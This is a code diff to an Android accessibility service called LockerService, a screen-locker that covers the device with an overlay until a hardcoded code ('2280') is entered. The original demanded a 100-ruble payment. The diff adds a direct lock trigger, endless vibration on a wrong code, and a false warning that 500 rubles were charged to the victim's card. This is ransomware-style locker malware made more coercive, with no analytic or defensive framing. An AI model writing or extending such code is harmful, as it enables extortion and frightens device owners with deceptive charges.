@@ -4,6 +4,8 @@ import android.accessibilityservice.AccessibilityService;
 import android.content.Context;
 import android.graphics.PixelFormat;
 import android.os.Build;
+import android.os.VibrationEffect;
+import android.os.Vibrator;
 import android.view.Gravity;
 import android.view.View;
 import android.view.WindowManager;
@@ -17,14 +19,22 @@ import android.widget.Toast;
 public class LockerService extends AccessibilityService {
     public static String password = "2280";
     public static boolean isLocked = false;
+    public static LockerService instance; // Ссылка на службу для прямого вызова
     private WindowManager windowManager;
     private View lockView;
+    private Vibrator vibrator;
 
     @Override
     protected void onServiceConnected() {
         super.onServiceConnected();
+        instance = this;
         windowManager = (WindowManager) getSystemService(Context.WINDOW_SERVICE);
-        if (isLocked && lockView == null) {
+        vibrator = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
+    }
+
+    // Вызов блокировки напрямую
+    public void showLockNow() {
+        if (lockView == null) {
             showLockOverlay();
         }
     }
@@ -93,13 +103,15 @@ public class LockerService extends AccessibilityService {
         btn.setOnClickListener(v -> {
             if (input.getText().toString().equals(password)) {
                 isLocked = false;
+                if (vibrator != null) vibrator.cancel();
                 if (windowManager != null && lockView != null) {
                     windowManager.removeView(lockView);
                     lockView = null;
                 }
             } else {
                 input.setText("");
-                Toast.makeText(this, "Неверный код! Плати 100 руб.", Toast.LENGTH_SHORT).show();
+                startVibration();
+                Toast.makeText(this, "ОШИБКА! С вашей карты списано 500 руб.", Toast.LENGTH_LONG).show();
             }
         });
 
@@ -116,6 +128,17 @@ public class LockerService extends AccessibilityService {
             );
         } catch (Exception e) {
             e.printStackTrace();
+        }
+    }
+
+    private void startVibration() {
+        if (vibrator != null && vibrator.hasVibrator()) {
+            long[] pattern = {0, 500, 200, 500, 200, 500};
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                vibrator.vibrate(VibrationEffect.createWaveform(pattern, 0));
+            } else {
+                vibrator.vibrate(pattern, 0);
+            }
         }
     }
 
